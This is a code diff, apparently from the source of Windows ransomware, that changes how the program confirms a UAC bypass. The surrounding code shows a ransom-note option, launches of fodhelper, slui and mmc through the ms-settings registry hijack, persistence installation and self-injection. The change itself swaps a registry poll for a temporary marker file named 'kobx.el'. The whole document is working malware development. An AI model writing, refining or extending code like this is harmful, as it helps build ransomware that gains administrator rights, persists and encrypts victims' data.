@@ -841,6 +841,8 @@ void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
       if (!_is_elevated()) {
+          WCHAR mk[MAX_PATH]; mk[0] = 0;
+          if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); DeleteFileW(mk); } else mk[0] = 0;
           WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
           WCHAR args[1024]; args[0] = 0;
           for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
@@ -859,15 +861,11 @@ void entry() {
             WCHAR c4[32]; lstrcpyW(c4, L"mmc.exe");
             if (CreateProcessW(0, c4, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s4, &p4)) { CloseHandle(p4.hThread); CloseHandle(p4.hProcess); } }
           { BOOL got = FALSE;
-            HMODULE ad = GetModuleHandleW(L"advapi32.dll");
-            typedef LONG (WINAPI *ROPE)(HKEY, LPCWSTR, DWORD, REGSAM, PHKEY);
-            ROPE rope = ad ? (ROPE)GetProcAddress(ad, "RegOpenKeyExW") : 0;
-            for (int t = 0; rope && t < 30 && !got; t++) {
-                HKEY tk;
-                if (rope(HKEY_CURRENT_USER, L"SOFTWARE\\Classes\\ms-settings\\Shell\\Open\\command", 0, KEY_READ, &tk) != ERROR_SUCCESS) got = TRUE;
-                else pRegCloseKey(tk);
-                if (!got) Sleep(100);
+            for (int t = 0; mk[0] && t < 30 && !got; t++) {
+                if (GetFileAttributesW(mk) != INVALID_FILE_ATTRIBUTES) got = TRUE;
+                else Sleep(100);
             }
+            if (got) DeleteFileW(mk);
             if (!got) {
           { STARTUPINFOW s5; ZeroMemory(&s5, sizeof(s5)); s5.cb = sizeof(s5); PROCESS_INFORMATION p5;
             WCHAR c5[32]; lstrcpyW(c5, L"slui.exe");
@@ -885,6 +883,7 @@ void entry() {
           }
           ExitProcess(0);
       }
+      { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
